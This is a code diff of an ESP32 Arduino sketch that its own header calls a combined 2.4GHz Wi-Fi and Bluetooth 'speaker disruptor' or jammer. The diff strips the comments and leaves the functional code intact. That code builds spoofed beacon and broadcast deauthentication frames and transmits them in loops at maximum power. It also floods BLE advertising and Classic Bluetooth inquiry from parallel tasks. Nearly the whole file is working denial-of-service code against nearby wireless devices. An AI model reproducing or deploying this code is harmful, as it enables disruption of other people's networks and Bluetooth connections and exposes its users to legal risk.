@@ -1,10 +1,3 @@
-// ============================================================
-// ESP32 Combined 2.4GHz Wi-Fi + BLE + Classic BT Speaker Disruptor
-// Target: ESP-WROOM-32
-// File: sketch/sketch.ino
-// Requires: ESP32 Arduino Core v2.0.x or v3.x
-// ============================================================
-
 #include <WiFi.h>
 #include <esp_wifi.h>
 #include <esp_coexist.h>
@@ -20,79 +13,62 @@ BluetoothSerial SerialBT;
 BLEServer* pServer = nullptr;
 BLEAdvertising* pAdvertising = nullptr;
 
-// Broadcast MAC for Wi-Fi deauth / disassoc frames
 const uint8_t broadcastMac[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 
-// ------------------------------------------------------------
-// Generate random MAC
-// ------------------------------------------------------------
 void generateRandomMAC(uint8_t* mac) {
   for (int i = 0; i < 6; i++) {
     mac[i] = esp_random() & 0xFF;
   }
-  mac[0] |= 0x02; // Locally administered bit
-  mac[0] &= 0xFE; // Unicast
+  mac[0] |= 0x02;
+  mac[0] &= 0xFE;
 }
 
-// ------------------------------------------------------------
-// Build 802.11 Deauth frame (26 bytes)
-// ------------------------------------------------------------
 int buildDeauthFrame(uint8_t* frame, const uint8_t* dest, const uint8_t* src, const uint8_t* bssid) {
-  frame[0] = 0xC0; // Type/Subtype: Deauthentication
+  frame[0] = 0xC0;
   frame[1] = 0x00;
-  frame[2] = 0x00; // Duration
+  frame[2] = 0x00;
   frame[3] = 0x00;
   memcpy(&frame[4], dest, 6);
   memcpy(&frame[10], src, 6);
   memcpy(&frame[16], bssid, 6);
-  frame[22] = 0x00; // Seq control
+  frame[22] = 0x00;
   frame[23] = 0x00;
-  frame[24] = 0x07; // Reason: Class 3 frame received from nonassociated station
+  frame[24] = 0x07;
   frame[25] = 0x00;
   return 26;
 }
 
-// ------------------------------------------------------------
-// Build 802.11 Beacon frame (spoofed, 60 bytes)
-// ------------------------------------------------------------
 int buildBeaconFrame(uint8_t* frame, const uint8_t* bssid, uint8_t channel) {
   memset(frame, 0, 60);
-  frame[0] = 0x80; // Beacon
+  frame[0] = 0x80;
   frame[1] = 0x00;
   frame[2] = 0x00;
   frame[3] = 0x00;
-  memcpy(&frame[4], broadcastMac, 6); // Dest
-  memcpy(&frame[10], bssid, 6);       // Src
-  memcpy(&frame[16], bssid, 6);       // BSSID
+  memcpy(&frame[4], broadcastMac, 6);
+  memcpy(&frame[10], bssid, 6);
+  memcpy(&frame[16], bssid, 6);
   frame[22] = 0x00;
   frame[23] = 0x00;
-  // Fixed parameters (timestamp 8 bytes + beacon interval 2 + cap 2)
-  frame[24] = 0x00; // Timestamp (zeroed)
-  frame[32] = 0x64; // Beacon interval 100ms
+  frame[24] = 0x00;
+  frame[32] = 0x64;
   frame[33] = 0x00;
-  frame[34] = 0x01; // Capability: ESS
+  frame[34] = 0x01;
   frame[35] = 0x00;
-  // SSID IE
-  frame[36] = 0x00; // SSID tag
-  frame[37] = 0x04; // length
+  frame[36] = 0x00;
+  frame[37] = 0x04;
   frame[38] = 'J';
   frame[39] = 'A';
   frame[40] = 'M';
   frame[41] = '!';
-  // Supported rates IE
   frame[42] = 0x01;
   frame[43] = 0x01;
   frame[44] = 0x82;
-  // DS Parameter IE (channel)
   frame[45] = 0x03;
   frame[46] = 0x01;
   frame[47] = channel;
   return 48;
 }
 
-// ------------------------------------------------------------
-// Task 1: Wi-Fi 2.4GHz Deauth + Beacon Flood (Core 0)
-// ------------------------------------------------------------
 void wifiFloodTask(void* parameter) {
   uint8_t deauthFrame[26];
   uint8_t beaconFrame[60];
@@ -109,13 +85,11 @@ void wifiFloodTask(void* parameter) {
         generateRandomMAC(bssid);
       }
 
-      // Send spoofed beacons
       buildBeaconFrame(beaconFrame, bssid, ch);
       for (int i = 0; i < 15; i++) {
         esp_wifi_80211_tx(WIFI_IF_STA, beaconFrame, 48, false);
       }
 
-      // Send broadcast deauth
       buildDeauthFrame(deauthFrame, broadcastMac, srcMac, bssid);
       for (int i = 0; i < 10; i++) {
         esp_wifi_80211_tx(WIFI_IF_STA, deauthFrame, 26, false);
@@ -124,9 +98,6 @@ void wifiFloodTask(void* parameter) {
   }
 }
 
-// ------------------------------------------------------------
-// Task 2: BLE Advertising Flood (Core 1)
-// ------------------------------------------------------------
 void bleFloodTask(void* parameter) {
   BLEAdvertisementData advData;
   BLEAdvertisementData scanData;
@@ -151,9 +122,6 @@ void bleFloodTask(void* parameter) {
   }
 }
 
-// ------------------------------------------------------------
-// Task 3: Classic Bluetooth Inquiry Flood (Core 1)
-// ------------------------------------------------------------
 void btClassicFloodTask(void* parameter) {
   esp_bt_gap_start_discovery(ESP_BT_INQ_MODE_GENERAL_INQUIRY, 10, 0);
 
@@ -165,35 +133,27 @@ void btClassicFloodTask(void* parameter) {
   }
 }
 
-// ------------------------------------------------------------
-// Setup
-// ------------------------------------------------------------
 void setup() {
   Serial.begin(115200);
   delay(1000);
   Serial.println("Combined 2.4GHz Jammer starting...");
 
-  // Init Wi-Fi in STA mode for raw 802.11 TX
   WiFi.mode(WIFI_MODE_STA);
   WiFi.disconnect();
   esp_wifi_set_promiscuous(true);
-  esp_wifi_set_max_tx_power(80); // 20 dBm
+  esp_wifi_set_max_tx_power(80);
   esp_wifi_set_ps(WIFI_PS_NONE);
 
-  // Coexistence balance between Wi-Fi and BT
   esp_coex_preference_set(ESP_COEX_PREFER_BALANCE);
 
-  // Init Classic BT
   SerialBT.begin("ESP32_JAM");
 
-  // Init BLE
   BLEDevice::init("JAMMER");
   pServer = BLEDevice::createServer();
   pAdvertising = BLEDevice::getAdvertising();
   pAdvertising->setMinInterval(0x20);
   pAdvertising->setMaxInterval(0x20);
 
-  // Pin Wi-Fi flood to Core 0, BT/BLE flood to Core 1
   xTaskCreatePinnedToCore(wifiFloodTask, "WiFiFlood", 4096, NULL, 12, NULL, 0);
   xTaskCreatePinnedToCore(bleFloodTask, "BLEFlood", 4096, NULL, 10, NULL, 1);
   xTaskCreatePinnedToCore(btClassicFloodTask, "BTClassic", 4096, NULL, 10, NULL, 1);
